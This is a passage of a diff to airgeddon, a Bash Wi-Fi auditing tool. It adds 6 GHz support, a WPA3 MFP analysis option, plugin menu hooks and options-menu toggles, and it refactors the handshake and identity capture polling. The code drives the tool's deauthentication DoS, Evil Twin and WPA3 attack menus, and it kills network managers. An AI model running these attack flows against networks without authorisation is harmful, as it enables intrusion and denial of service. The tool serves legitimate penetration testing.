-				if check_interface_coherence; then
-					interface="${new_interface}"
-					phy_interface=$(physical_interface_finder "${interface}")
-					check_interface_supported_bands "${phy_interface}" "main_wifi_interface"
-				else
-					interface="${new_interface}"
+			if ! new_interface=$(resolve_interface_name "${1}" "${new_interface}" "monitor" "${original_phy}" "${original_mac}"); then
+				if ! ip link show dev "${1}" > /dev/null 2>&1; then
+					interface=""
+					phy_interface=""
+					interface_mac=""
+					ifacemode=""
+					register_selected_interface "main" "" ""
 				fi
+				current_iface_on_messages="${1}"
+				echo
+				language_strings "${language}" 854 "red"
+				language_strings "${language}" 115 "read"
+				if [ -z "${interface}" ]; then
+					select_interface
+				fi
+				return 1
+			fi
+			ifacemode="Monitor"
+
+			if [ "${interface}" != "${new_interface}" ]; then
+				interface="${new_interface}"
+				phy_interface=$(physical_interface_finder "${interface}")
+				check_interface_supported_bands "${phy_interface}" "main_wifi_interface"
+				interface_mac=$(cat "/sys/class/net/${interface}/address" 2> /dev/null)
 				current_iface_on_messages="${interface}"
+				register_selected_interface "main" "${interface}" "${phy_interface}"
 				echo
 				language_strings "${language}" 21 "yellow"
 			fi
@@ -1947,13 +2294,10 @@ function monitor_option() {
 				return 1
 			fi
 		else
-			if [ "${check_kill_needed}" -eq 1 ]; then
-				language_strings "${language}" 19 "blue"
-				${airmon} check kill > /dev/null 2>&1
-				nm_processes_killed=1
-			fi
+			run_airmon_check_kill "legacy" "show_message"
 
 			secondary_interface_airmon_compatible=1
+			desired_interface_name=""
 			new_secondary_interface=$(${airmon} start "${1}" 2> /dev/null | grep monitor)
 			[[ ${new_secondary_interface} =~ ^You[[:space:]]already[[:space:]]have[[:space:]]a[[:space:]]([A-Za-z0-9]+)[[:space:]]device ]] && desired_interface_name="${BASH_REMATCH[1]}"
 
@@ -1966,9 +2310,24 @@ function monitor_option() {
 
 			[[ ${new_secondary_interface} =~ \]?([A-Za-z0-9]+)\)?$ ]] && new_secondary_interface="${BASH_REMATCH[1]}"
 
+			if ! new_secondary_interface=$(resolve_interface_name "${1}" "${new_secondary_interface}" "monitor" "${original_phy}" "${original_mac}"); then
+				if ! ip link show dev "${1}" > /dev/null 2>&1; then
+					secondary_wifi_interface=""
+					secondary_phy_interface=""
+					register_selected_interface "secondary" "" ""
+				fi
+				current_iface_on_messages="${1}"
+				echo
+				language_strings "${language}" 854 "red"
+				language_strings "${language}" 115 "read"
+				return 1
+			fi
+
 			if [ "${1}" != "${new_secondary_interface}" ]; then
 				secondary_wifi_interface="${new_secondary_interface}"
+				secondary_phy_interface=$(physical_interface_finder "${secondary_wifi_interface}")
 				current_iface_on_messages="${secondary_wifi_interface}"
+				register_selected_interface "secondary" "${secondary_wifi_interface}" "${secondary_phy_interface}"
 				echo
 				language_strings "${language}" 21 "yellow"
 			fi
@@ -2058,8 +2417,8 @@ function hookable_wpa3_attacks_menu() {
 	language_strings "${language}" 49
 	language_strings "${language}" 50 "separator"
 	language_strings "${language}" 774 wpa3_downgrade_attack_dependencies[@]
-	language_strings "${language}" 756 "${plugin_x_under_construction}"
-	language_strings "${language}" 757 "${plugin_y_under_construction}"
+	language_strings "${language}" 840 wpa3_mfp_analysis_dependencies[@]
+	print_wpa3_plugin_menu_options
 	print_hint
 
 	read -rp "> " wpa3_option
@@ -2098,7 +2457,9 @@ function hookable_wpa3_attacks_menu() {
 						if explore_for_targets_option "WPA3"; then
 							if validate_wpa3_network "only_mixed" "${tmpdir}nws-01.cap"; then
 								if validate_network_type "personal"; then
-									wpa3_dos_menu
+									if check_6ghz_thirdparty_tools_compatibility; then
+										wpa3_dos_menu
+									fi
 								fi
 							fi
 						fi
@@ -2111,17 +2472,100 @@ function hookable_wpa3_attacks_menu() {
 			fi
 		;;
 		6)
-			"${plugin_x}"
-		;;
-		7)
-			"${plugin_y}"
+			if contains_element "${wpa3_option}" "${forbidden_options[@]}"; then
+				forbidden_menu_option
+			else
+				if [ "${enc}" = "WPA3" ]; then
+					if validate_wpa3_network; then
+						analyze_wpa3_mfp_status
+					fi
+				else
+					if [ -n "${bssid}" ]; then
+						echo
+						language_strings "${language}" 759 "red"
+						echo
+						language_strings "${language}" 125 "yellow"
+						language_strings "${language}" 115 "read"
+					fi
+
+					if explore_for_targets_option "WPA3"; then
+						if validate_wpa3_network; then
+							analyze_wpa3_mfp_status
+						fi
+					fi
+				fi
+			fi
 		;;
 		*)
-			invalid_menu_option
+			if ! { [[ "${wpa3_option}" =~ ^[0-9]+$ ]] && exec_wpa3_plugin_menu_option "${wpa3_option}"; }; then
+				invalid_menu_option
+			fi
 		;;
 	esac
 
 	hookable_wpa3_attacks_menu
+}
+
+#Register a WPA3 plugin menu option
+function register_wpa3_plugin_menu_option() {
+
+	debug_print
+
+	if [ -n "${1}" ] && [ -n "${2}" ]; then
+		wpa3_plugin_menu_option_functions+=("${1}")
+		wpa3_plugin_menu_option_language_strings+=("${2}")
+	fi
+}
+
+#Print registered WPA3 plugin menu options
+function print_wpa3_plugin_menu_options() {
+
+	debug_print
+
+	local option_counter=7
+	local plugin_counter
+	local option_spacer
+	local menu_text
+
+	for plugin_counter in "${!wpa3_plugin_menu_option_language_strings[@]}"; do
+		if [ ${#option_counter} -eq 1 ]; then
+			option_spacer="  "
+		else
+			option_spacer=" "
+		fi
+
+		menu_text=$(replace_string_vars "${language}" "${wpa3_plugin_menu_option_language_strings[${plugin_counter}]}")
+		last_echo "${option_counter}.${option_spacer}${menu_text}" "${normal_color}"
+		option_counter=$((option_counter + 1))
+	done
+}
+
+#Execute a registered WPA3 plugin menu option
+function exec_wpa3_plugin_menu_option() {
+
+	debug_print
+
+	local selected_option
+	local plugin_counter
+	local plugin_function
+
+	selected_option=$((10#${1}))
+	if [ "${selected_option}" -lt 7 ]; then
+		return 1
+	fi
+
+	plugin_counter=$((selected_option - 7))
+	if [ "${plugin_counter}" -ge "${#wpa3_plugin_menu_option_functions[@]}" ]; then
+		return 1
+	fi
+
+	plugin_function="${wpa3_plugin_menu_option_functions[${plugin_counter}]}"
+	if ! declare -F "${plugin_function}" > /dev/null; then
+		return 1
+	fi
+
+	"${plugin_function}"
+	return 0
 }
 
 #Option menu
@@ -2180,6 +2624,11 @@ function option_menu() {
 	else
 		language_strings "${language}" 593
 	fi
+	if "${AIRGEDDON_6GHZ_ENABLED:-true}"; then
+		language_strings "${language}" 817
+	else
+		language_strings "${language}" 818
+	fi
 	if [ "${AIRGEDDON_WINDOWS_HANDLING}" = "xterm" ]; then
 		language_strings "${language}" 616
 	else
@@ -2204,6 +2653,11 @@ function option_menu() {
 		language_strings "${language}" 765
 	else
 		language_strings "${language}" 766
+	fi
+	if "${AIRGEDDON_EVIL_TWIN_SOUNDS:-true}"; then
+		language_strings "${language}" 804
+	else
+		language_strings "${language}" 805
 	fi
 	language_strings "${language}" 447
 	print_hint
@@ -2419,11 +2873,21 @@ function option_menu() {
 		;;
 		9)
 			if "${AIRGEDDON_5GHZ_ENABLED:-true}"; then
+				if "${AIRGEDDON_6GHZ_ENABLED:-true}"; then
+					echo
+					language_strings "${language}" 825 "yellow"
+				fi
 				ask_yesno 596 "yes"
 				if [ "${yesno}" = "y" ]; then
 					if option_toggle "AIRGEDDON_5GHZ_ENABLED"; then
-						echo
-						language_strings "${language}" 598 "blue"
+						if "${AIRGEDDON_6GHZ_ENABLED:-true}"; then
+							option_toggle "AIRGEDDON_6GHZ_ENABLED"
+							echo
+							language_strings "${language}" 826 "blue"
+						else
+							echo
+							language_strings "${language}" 598 "blue"
+						fi
 					else
 						echo
 						language_strings "${language}" 417 "red"
@@ -2445,6 +2909,55 @@ function option_menu() {
 			fi
 		;;
 		10)
+			if "${AIRGEDDON_6GHZ_ENABLED:-true}"; then
+				ask_yesno 821 "yes"
+				if [ "${yesno}" = "y" ]; then
+					if option_toggle "AIRGEDDON_6GHZ_ENABLED"; then
+						echo
+						language_strings "${language}" 823 "blue"
+					else
+						echo
+						language_strings "${language}" 417 "red"
+					fi
+					language_strings "${language}" 115 "read"
+				fi
+			else
+				local enable_5ghz_for_6ghz=0
+				if ! "${AIRGEDDON_5GHZ_ENABLED:-true}"; then
+					echo
+					language_strings "${language}" 828 "yellow"
+					enable_5ghz_for_6ghz=1
+				fi
+				ask_yesno 822 "yes"
+				if [ "${yesno}" = "y" ]; then
+					if [ "${enable_5ghz_for_6ghz}" -eq 1 ]; then
+						if ! option_toggle "AIRGEDDON_5GHZ_ENABLED"; then
+							echo
+							language_strings "${language}" 417 "red"
+						else
+							if option_toggle "AIRGEDDON_6GHZ_ENABLED"; then
+								echo
+								language_strings "${language}" 829 "blue"
+							else
+								echo
+								language_strings "${language}" 417 "red"
+							fi
+						fi
+
+					else
+						if option_toggle "AIRGEDDON_6GHZ_ENABLED"; then
+							echo
+							language_strings "${language}" 824 "blue"
+						else
+							echo
+							language_strings "${language}" 417 "red"
+						fi
+					fi
+					language_strings "${language}" 115 "read"
+				fi
+			fi
+		;;
+		11)
 			if [ "${AIRGEDDON_WINDOWS_HANDLING}" = "xterm" ]; then
 				ask_yesno 657 "yes"
 				if [ "${yesno}" = "y" ]; then
@@ -2463,7 +2976,7 @@ function option_menu() {
 				fi
 			fi
 		;;
-		11)
+		12)
 			ask_yesno 639 "yes"
 			if [ "${yesno}" = "y" ]; then
 				mdk_version_toggle
@@ -2473,7 +2986,7 @@ function option_menu() {
 				language_strings "${language}" 115 "read"
 			fi
 		;;
-		12)
+		13)
 			if "${AIRGEDDON_PLUGINS_ENABLED:-true}"; then
 				ask_yesno 655 "yes"
 			else
@@ -2491,7 +3004,7 @@ function option_menu() {
 				language_strings "${language}" 115 "read"
 			fi
 		;;
-		13)
+		14)
 			if "${AIRGEDDON_FORCE_NETWORK_MANAGER_KILLING:-true}"; then
 				ask_yesno 692 "yes"
 				if [ "${yesno}" = "y" ]; then
@@ -2518,7 +3031,7 @@ function option_menu() {
 				fi
 			fi
 		;;
-		14)
+		15)
 			if "${AIRGEDDON_EVIL_TWIN_ESSID_STRIPPING:-true}"; then
 				ask_yesno 767 "yes"
 				if [ "${yesno}" = "y" ]; then
@@ -2546,7 +3059,35 @@ function option_menu() {
 				fi
 			fi
 		;;
-		15)
+		16)
+			if "${AIRGEDDON_EVIL_TWIN_SOUNDS:-true}"; then
+				ask_yesno 806 "yes"
+				if [ "${yesno}" = "y" ]; then
+					if option_toggle "AIRGEDDON_EVIL_TWIN_SOUNDS"; then
+						echo
+						language_strings "${language}" 808 "blue"
+					else
+						echo
+						language_strings "${language}" 417 "red"
+					fi
+					language_strings "${language}" 115 "read"
+				fi
+			else
+				ask_yesno 807 "yes"
+				if [ "${yesno}" = "y" ]; then
+
+					if option_toggle "AIRGEDDON_EVIL_TWIN_SOUNDS"; then
+						echo
+						language_strings "${language}" 809 "blue"
+					else
+						echo
+						language_strings "${language}" 417 "red"
+					fi
+					language_strings "${language}" 115 "read"
+				fi
+			fi
+		;;
+		17)
 			ask_yesno 478 "yes"
 			if [ "${yesno}" = "y" ]; then
 				get_current_permanent_language
@@ -2822,7 +3363,11 @@ function dos_pursuit_mode_et_handler() {
 
 		if select_secondary_interface "dos_pursuit_mode"; then
 
-			if [[ "${dos_pursuit_mode}" -eq 1 ]] && [[ -n "${channel}" ]] && [[ "${channel}" -gt 14 ]] && [[ "${interfaces_band_info['secondary_wifi_interface','5Ghz_allowed']}" -eq 0 ]]; then
+			if [[ -n "${channel}" ]] && [[ -z "${target_band_id}" ]]; then
+				set_target_band_id_from_channel
+			fi
+
+			if [[ "${dos_pursuit_mode}" -eq 1 && ( ("${target_band_id}" = "${band_6ghz}" && "${interfaces_band_info['secondary_wifi_interface','6Ghz_allowed']}" -eq 0) || ("${target_band_id}" = "${band_5ghz}" && "${interfaces_band_info['secondary_wifi_interface','5Ghz_allowed']}" -eq 0) ) ]]; then
 				echo
 				language_strings "${language}" 394 "red"
 				language_strings "${language}" 115 "read"
@@ -2867,7 +3412,7 @@ function dos_pursuit_mode_et_handler() {
 	return 0
 }
 
-#Secondary interface selection menu for Evil Twin, Enterprise attacks and DoS pursuit mode
+#Secondary interface selection menu for Evil Twin, Enterprise attacks DoS pursuit mode and others
 function select_secondary_interface() {
 
 	debug_print
@@ -2877,6 +3422,10 @@ function select_secondary_interface() {
 	fi
 
 	if [ "${return_to_enterprise_main_menu}" -eq 1 ]; then
+		return 1
+	fi
+
+	if [ "${return_to_wpa3_main_menu}" -eq 1 ]; then
 		return 1
 	fi
 
@@ -2891,6 +3440,8 @@ function select_secondary_interface() {
 				language_strings "${language}" 523 "title"
 			;;
 		esac
+	elif [ "${FUNCNAME[6]}" = "hookable_wpa3_attacks_menu" ]; then
+		current_menu="wpa3_attacks_menu"
 	elif [[ -z "${enterprise_mode}" ]] && [[ -z "${et_mode}" ]]; then
 		current_menu="dos_attacks_menu"
 	elif [[ -z "${enterprise_mode}" ]] && [[ -n "${et_mode}" ]]; then
@@ -2914,7 +3465,7 @@ function select_secondary_interface() {
 		esac
 	fi
 
-	if [ "${1}" = "dos_pursuit_mode" ]; then
+	if [[ "${1}" = "dos_pursuit_mode" ]] || [[ "${1}" = "secondary_interface" ]]; then
 		readarray -t secondary_ifaces < <(iw dev | grep "Interface" | awk '{print $2}' | grep "${interface}" -v)
 	elif [ "${1}" = "internet" ]; then
 		if [ -n "${secondary_wifi_interface}" ]; then
@@ -2925,10 +3476,11 @@ function select_secondary_interface() {
 	fi
 
 	if [ ${#secondary_ifaces[@]} -eq 1 ]; then
-		if [ "${1}" = "dos_pursuit_mode" ]; then
+		if [[ "${1}" = "dos_pursuit_mode" ]] || [[ "${1}" = "secondary_interface" ]]; then
 			secondary_wifi_interface="${secondary_ifaces[0]}"
 			secondary_phy_interface=$(physical_interface_finder "${secondary_wifi_interface}")
 			check_interface_supported_bands "${secondary_phy_interface}" "secondary_wifi_interface"
+			register_selected_interface "secondary" "${secondary_wifi_interface}" "${secondary_phy_interface}" "check_conflicts"
 		elif [ "${1}" = "internet" ]; then
 			internet_interface="${secondary_ifaces[0]}"
 		fi
@@ -2942,7 +3494,7 @@ function select_secondary_interface() {
 	option_counter=0
 	for item in "${secondary_ifaces[@]}"; do
 		if [ "${option_counter}" -eq 0 ]; then
-			if [ "${1}" = "dos_pursuit_mode" ]; then
+			if [[ "${1}" = "dos_pursuit_mode" ]] || [[ "${1}" = "secondary_interface" ]]; then
 				echo
 				language_strings "${language}" 511 "green"
 			elif [ "${1}" = "internet" ]; then
@@ -2952,6 +3504,8 @@ function select_secondary_interface() {
 			print_simple_separator
 			if [ -n "${enterprise_mode}" ]; then
 				language_strings "${language}" 521
+			elif [ "${FUNCNAME[6]}" = "hookable_wpa3_attacks_menu" ]; then
+				language_strings "${language}" 776
 			else
 				language_strings "${language}" 266
 			fi
@@ -2986,7 +3540,7 @@ function select_secondary_interface() {
 		fi
 
 		echo
-		if [ "${1}" = "dos_pursuit_mode" ]; then
+		if [[ "${1}" = "dos_pursuit_mode" ]] || [[ "${1}" = "secondary_interface" ]]; then
 			language_strings "${language}" 510 "red"
 		elif [ "${1}" = "internet" ]; then
 			language_strings "${language}" 280 "red"
@@ -3012,6 +3566,8 @@ function select_secondary_interface() {
 	elif [[ ! ${secondary_iface} =~ ^[[:digit:]]+$ ]] || ((secondary_iface < 1 || secondary_iface > option_counter)); then
 		if [ "${1}" = "dos_pursuit_mode" ]; then
 			invalid_secondary_iface_selected "dos_pursuit_mode"
+		elif [ "${1}" = "secondary_interface" ]; then
+			invalid_secondary_iface_selected "secondary_interface"
 		else
 			invalid_secondary_iface_selected "internet"
 		fi
@@ -3020,10 +3576,11 @@ function select_secondary_interface() {
 		for item2 in "${secondary_ifaces[@]}"; do
 			option_counter2=$((option_counter2 + 1))
 			if [ "${secondary_iface}" = "${option_counter2}" ]; then
-				if [ "${1}" = "dos_pursuit_mode" ]; then
+				if [[ "${1}" = "dos_pursuit_mode" ]] || [[ "${1}" = "secondary_interface" ]]; then
 					secondary_wifi_interface=${item2}
 					secondary_phy_interface=$(physical_interface_finder "${secondary_wifi_interface}")
 					check_interface_supported_bands "${secondary_phy_interface}" "secondary_wifi_interface"
+					register_selected_interface "secondary" "${secondary_wifi_interface}" "${secondary_phy_interface}" "check_conflicts"
 				elif [ "${1}" = "internet" ]; then
 					internet_interface=${item2}
 				fi
@@ -3056,9 +3613,9 @@ function select_deauther_interface() {
 	language_strings "${language}" 47 "green"
 	print_simple_separator
 	if [ "${interface_role}" = "primary" ]; then
-		prompt_id=809
+		prompt_id=861
 	else
-		prompt_id=810
+		prompt_id=862
 	fi
 	language_strings "${language}" "${prompt_id}" "green"
 	print_simple_separator
@@ -3116,7 +3673,7 @@ function select_deauther_interfaces() {
 	readarray -t deauther_ifaces < <(iw dev | awk '/Interface/ {print $2}')
 	if [ ${#deauther_ifaces[@]} -eq 0 ]; then
 		echo
-		language_strings "${language}" 814 "red"
+		language_strings "${language}" 866 "red"
 		language_strings "${language}" 115 "read"
 		return 1
 	fi
@@ -3138,7 +3695,7 @@ function ask_deauther_instance_count() {
 	debug_print
 	local selected_count
 	while true; do
-		language_strings "${language}" 816 "green"
+		language_strings "${language}" 869 "green"
 		if ! read -rp "> " selected_count; then
 			return 1
 		fi
@@ -3176,6 +3733,14 @@ function select_interface() {
 	debug_print
 
 	local interface_menu_band
+	local interface_menu_standard
+	local menu_phy_interface
+	local prev_standard_80211n
+	local prev_standard_80211ac
+	local prev_standard_80211ax
+	local prev_standard_80211be
+	local prev_wifi_standard_short
+	local prev_6ghz_allowed
 
 	clear
 	language_strings "${language}" 88 "title"
@@ -3197,6 +3762,7 @@ function select_interface() {
 			language_strings "${language}" 245 "blue"
 		else
 			interface_menu_band=""
+			interface_menu_standard=""
 			if check_interface_wifi "${item}"; then
 				interface_menu_band+="${blue_color}// ${pink_color}"
 				get_5ghz_band_info_from_phy_interface "$(physical_interface_finder "${item}")"
@@ -3208,12 +3774,42 @@ function select_interface() {
 						interface_menu_band+="${band_24ghz}, ${band_5ghz}"
 					;;
 				esac
+				get_6ghz_band_info_from_phy_interface "$(physical_interface_finder "${item}")"
+				if [ "$?" -ne 1 ]; then
+					interface_menu_band+=", ${band_6ghz}"
+				fi
+
+				menu_phy_interface=$(physical_interface_finder "${item}")
+				if [ -n "${menu_phy_interface}" ]; then
+					prev_standard_80211n=${standard_80211n}
+					prev_standard_80211ac=${standard_80211ac}
+					prev_standard_80211ax=${standard_80211ax}
+					prev_standard_80211be=${standard_80211be}
+					prev_wifi_standard_short=${wifi_standard_short}
+					prev_6ghz_allowed=${interfaces_band_info['main_wifi_interface','6Ghz_allowed']}
+
+					get_6ghz_band_info_from_phy_interface "${menu_phy_interface}"
+					if [ "$?" -eq 0 ]; then
+						interfaces_band_info['main_wifi_interface','6Ghz_allowed']=1
+					else
+						interfaces_band_info['main_wifi_interface','6Ghz_allowed']=0
+					fi
+					check_supported_standards "${menu_phy_interface}"
+					interface_menu_standard="${wifi_standard_short}"
+
+					standard_80211n=${prev_standard_80211n}
+					standard_80211ac=${prev_standard_80211ac}
+					standard_80211ax=${prev_standard_80211ax}
+					standard_80211be=${prev_standard_80211be}
+					wifi_standard_short=${prev_wifi_standard_short}
+					interfaces_band_info['main_wifi_interface','6Ghz_allowed']=${prev_6ghz_allowed}
+				fi
 			fi
 
 			if [ "${is_rtl_language}" -eq 1 ]; then
-				echo -e "${interface_menu_band} ${blue_color}// ${normal_color}${chipset} ${yellow_color}:Chipset${normal_color}"
+				echo -e "${interface_menu_band} ${brown_color}${interface_menu_standard}${normal_color} ${blue_color}// ${normal_color}${chipset} ${yellow_color}:Chipset${normal_color}"
 			else
-				echo -e "${interface_menu_band} ${blue_color}// ${yellow_color}Chipset:${normal_color} ${chipset}"
+				echo -e "${interface_menu_band} ${brown_color}${interface_menu_standard}${normal_color} ${blue_color}// ${yellow_color}Chipset:${normal_color} ${chipset}"
 			fi
 		fi
 	done
@@ -3245,6 +3841,12 @@ function select_interface() {
 					standard_80211ac=0
 					standard_80211ax=0
 					standard_80211be=0
+					wifi_standard_short=""
+				fi
+				if check_interface_wifi "${interface}"; then
+					register_selected_interface "main" "${interface}" "${phy_interface}" "check_conflicts"
+				else
+					register_selected_interface "main" "" ""
 				fi
 				break
 			fi
@@ -3308,6 +3910,8 @@ function read_channel() {
 	echo
 	if [ "${interfaces_band_info['main_wifi_interface','5Ghz_allowed']}" -eq 0 ]; then
 		language_strings "${language}" 25 "green"
+	elif [ "${interfaces_band_info['main_wifi_interface','6Ghz_allowed']}" -eq 1 ]; then
+		language_strings "${language}" 838 "green"
 	else
 		language_strings "${language}" 517 "green"
 	fi
@@ -3327,16 +3931,16 @@ function ask_channel() {
 	local regexp
 	if [ "${interfaces_band_info['main_wifi_interface','5Ghz_allowed']}" -eq 0 ]; then
 		regexp="^${valid_channels_24_ghz_regexp}$"
+	elif [ "${interfaces_band_info['main_wifi_interface','6Ghz_allowed']}" -eq 1 ]; then
+		regexp="^${valid_channels_24_5_and_6_ghz_regexp}$"
 	else
 		regexp="^${valid_channels_24_and_5_ghz_regexp}$"
 	fi
 
 	if [ "${1}" = "wps" ]; then
 		if [[ -n "${wps_channel}" ]] && [[ "${wps_channel}" -gt 14 ]]; then
-			if [ "${interfaces_band_info['main_wifi_interface','5Ghz_allowed']}" -eq 0 ]; then
-				echo
-				language_strings "${language}" 515 "red"
-				language_strings "${language}" 115 "read"
+			set_wps_target_band_id_from_channel
+			if ! check_target_band_supported_by_interface "main_wifi_interface" "wps"; then
 				return 1
 			fi
 		fi
@@ -3344,23 +3948,118 @@ function ask_channel() {
 		while [[ ! ${wps_channel} =~ ${regexp} ]]; do
 			read_channel "wps"
 		done
+
+		set_wps_target_band_id_from_channel
+
 		echo
 		language_strings "${language}" 365 "blue"
+		echo
+		language_strings "${language}" 835 "blue"
 	else
 		if [[ -n "${channel}" ]] && [[ "${channel}" -gt 14 ]]; then
-			if [ "${interfaces_band_info['main_wifi_interface','5Ghz_allowed']}" -eq 0 ]; then
-				echo
-				language_strings "${language}" 515 "red"
-				language_strings "${language}" 115 "read"
+			set_target_band_id_from_channel
+			if ! check_target_band_supported_by_interface "main_wifi_interface"; then
 				return 1
 			fi
+		fi
+
+		local channel_was_valid=0
+		if [[ ${channel} =~ ${regexp} ]]; then
+			channel_was_valid=1
 		fi
 
 		while [[ ! ${channel} =~ ${regexp} ]]; do
 			read_channel
 		done
+
+		if [[ "${channel_was_valid}" -eq 0 ]] || [[ -z "${target_band_id}" ]]; then
+			set_target_band_id_from_channel
+		fi
+
 		echo
 		language_strings "${language}" 26 "blue"
+		echo
+		language_strings "${language}" 834 "blue"
+	fi
+
+	return 0
+}
+
+#Set target band id based on selected channel
+function set_target_band_id_from_channel() {
+
+	debug_print
+
+	target_band_id=""
+	local pure_wpa3_target=0
+
+	if [[ -z "${channel}" ]] || [[ ! "${channel}" =~ ^[0-9]+$ ]]; then
+		return
+	fi
+
+	if [[ -n "${selected_target_network}" ]] && [[ "${types[${selected_target_network}]}" =~ ^[[:blank:]](SAE)$ ]]; then
+		pure_wpa3_target=1
+	fi
+
+	if [ "${channel}" -le 14 ]; then
+		if [ "${interfaces_band_info['main_wifi_interface','6Ghz_allowed']}" -eq 1 ] && [ "${scan_6ghz_enabled}" != "0" ] && [[ "${channel}" =~ ^(1|5|9|13)$ ]] && [ "${pure_wpa3_target}" -eq 1 ]; then
+			ask_yesno 831 "no"
+			if [ "${yesno}" = "y" ]; then
+				target_band_id="${band_6ghz}"
+			else
+				target_band_id="${band_24ghz}"
+			fi
+		else
+			target_band_id="${band_24ghz}"
+		fi
+	elif [ "${interfaces_band_info['main_wifi_interface','6Ghz_allowed']}" -eq 1 ] && [ "${scan_6ghz_enabled}" != "0" ] && contains_element "${channel}" "${channels_5ghz_list[@]}" && contains_element "${channel}" "${channels_6ghz_list[@]}" && [ "${pure_wpa3_target}" -eq 1 ]; then
+		ask_yesno 839 "no"
+		if [ "${yesno}" = "y" ]; then
+			target_band_id="${band_6ghz}"
+		else
+			target_band_id="${band_5ghz}"
+		fi
+	elif [ "${interfaces_band_info['main_wifi_interface','6Ghz_allowed']}" -eq 1 ] && [ "${scan_6ghz_enabled}" != "0" ] && [[ "${channel}" =~ ^${valid_channels_6_ghz_regexp}$ ]] && [ "${pure_wpa3_target}" -eq 1 ]; then
+		target_band_id="${band_6ghz}"
+	else
+		target_band_id="${band_5ghz}"
+	fi
+}
+
+#Set WPS target band id based on selected channel
+function set_wps_target_band_id_from_channel() {
+
+	debug_print
+
+	wps_target_band_id=""
+
+	if [[ -z "${wps_channel}" ]] || [[ ! "${wps_channel}" =~ ^[0-9]+$ ]]; then
+		return
+	fi
+
+	if [ "${wps_channel}" -le 14 ]; then
+		wps_target_band_id="${band_24ghz}"
+	else
+		wps_target_band_id="${band_5ghz}"
+	fi
+}
+
+#Set DoS pursuit mode target band id based on a 2.4/5Ghz channel
+function set_dos_pursuit_mode_target_band_id() {
+
+	debug_print
+
+	local dos_pm_channel="${1}"
+	dos_pm_current_target_band_id=""
+
+	if [[ -z "${dos_pm_channel}" ]] || [[ ! "${dos_pm_channel}" =~ ^[0-9]+$ ]]; then
+		return 1
+	fi
+
+	if [ "${dos_pm_channel}" -le 14 ]; then
+		dos_pm_current_target_band_id="${band_24ghz}"
+	else
+		dos_pm_current_target_band_id="${band_5ghz}"
 	fi
 
 	return 0
@@ -3598,6 +4297,10 @@ function read_timeout() {
 			min_max_timeout="10-100"
 			timeout_shown="${timeout_wpa3_downgrade}"
 		;;
+		"wpa3_mfp_analysis")
+			min_max_timeout="10-100"
+			timeout_shown="${timeout_wpa3_mfp_analysis}"
+		;;
 	esac
 
 	language_strings "${language}" 393 "green"
@@ -3631,6 +4334,9 @@ function ask_timeout() {
 		"wpa3_downgrade")
 			local regexp="^[1-9][0-9]$|^100$|^$"
 		;;
+		"wpa3_mfp_analysis")
+			local regexp="^[1-9][0-9]$|^100$|^$"
+		;;
 	esac
 
 	timeout=0
@@ -3661,6 +4367,9 @@ function ask_timeout() {
 			"wpa3_downgrade")
 				timeout="${timeout_wpa3_downgrade}"
 			;;
+			"wpa3_mfp_analysis")
+				timeout="${timeout_wpa3_mfp_analysis}"
+			;;
 		esac
 	fi
 
@@ -3687,6 +4396,9 @@ function ask_timeout() {
 		"wpa3_downgrade")
 			timeout_wpa3_downgrade="${timeout}"
 		;;
+		"wpa3_mfp_analysis")
+			timeout_wpa3_mfp_analysis="${timeout}"
+		;;
 	esac
 
 	language_strings "${language}" 391 "blue"
@@ -3697,21 +4409,9 @@ function enterprise_certificates_check() {
 
 	debug_print
 
-	local time_counter=0
-	while true; do
-		sleep 5
-		check_certificates_in_capture_file
+	declare -ga certificates_array=()
 
-		time_counter=$((time_counter + 5))
-		if [ "${time_counter}" -ge "${timeout_certificates_analysis}" ]; then
-			break
-		fi
-	done
-
-	kill "${processidenterpriseidentitiescertificatescapture}" &> /dev/null
-	if [ "${AIRGEDDON_WINDOWS_HANDLING}" = "tmux" ]; then
-		tmux kill-window -t "${session_name}:Certificates Analysis"
-	fi
+	interruptible_capture_poll "${timeout_certificates_analysis}" 0 "${processidenterpriseidentitiescertificatescapture}" "Certificates Analysis" check_certificates_in_capture_file
 }
 
 #Handle the proccess of checking enterprise identities capture
@@ -3719,21 +4419,9 @@ function enterprise_identities_check() {
 
 	debug_print
 
-	local time_counter=0
-	while true; do
-		sleep 5
-		check_identities_in_capture_file
+	declare -ga identities_array=()
 
-		time_counter=$((time_counter + 5))
-		if [ "${time_counter}" -ge "${timeout_capture_identities}" ]; then
-			break
-		fi
-	done
-
-	kill "${processidenterpriseidentitiescertificatescapture}" &> /dev/null
-	if [ "${AIRGEDDON_WINDOWS_HANDLING}" = "tmux" ]; then
-		tmux kill-window -t "${session_name}:Capturing Identities"
-	fi
+	interruptible_capture_poll "${timeout_capture_identities}" 0 "${processidenterpriseidentitiescertificatescapture}" "Capturing Identities" check_identities_in_capture_file
 }
 
 #Handle the proccess of checking decloak capture
@@ -3741,23 +4429,7 @@ function decloak_check() {
 
 	debug_print
 
-	local time_counter=0
-	while true; do
-		sleep 5
-		if check_essid_in_capture_file; then
-			break
-		fi
-
-		time_counter=$((time_counter + 5))
-		if [ "${time_counter}" -ge "${timeout_capture_handshake_decloak}" ]; then
-			break
-		fi
-	done
-
-	kill "${processiddecloak}" &> /dev/null
-	if [ "${AIRGEDDON_WINDOWS_HANDLING}" = "tmux" ]; then
-		tmux kill-window -t "${session_name}:Decloaking"
-	fi
+	interruptible_capture_poll "${timeout_capture_handshake_decloak}" 1 "${processiddecloak}" "Decloaking" check_essid_in_capture_file
 }
 
 #Handle the proccess of checking handshake capture
@@ -3765,23 +4437,7 @@ function handshake_capture_check() {
 
 	debug_print
 
-	local time_counter=0
-	while true; do
-		sleep 5
-		if check_bssid_in_captured_file "${tmpdir}${standardhandshake_filename}" "silent" "only_handshake"; then
-			break
-		fi
-
-		time_counter=$((time_counter + 5))
-		if [ "${time_counter}" -ge "${timeout_capture_handshake_decloak}" ]; then
-			break
-		fi
-	done
-
-	kill "${processidcapture}" &> /dev/null
-	if [ "${AIRGEDDON_WINDOWS_HANDLING}" = "tmux" ]; then
-		tmux kill-window -t "${session_name}:Capturing Handshake"
-	fi
+	interruptible_capture_poll "${timeout_capture_handshake_decloak}" 1 "${processidcapture}" "Capturing Handshake" check_bssid_in_captured_file "${tmpdir}${standardhandshake_filename}" "silent" "only_handshake"
 }
 
 #Generate the needed config files for certificates creation
@@ -4138,13 +4794,8 @@ function enterprise_identities_and_certitifcates_analysis() {
 		return 1
 	fi
 
-	if [ "${channel}" -gt 14 ]; then
-		if [ "${interfaces_band_info['main_wifi_interface','5Ghz_allowed']}" -eq 0 ]; then
-			echo
-			language_strings "${language}" 515 "red"
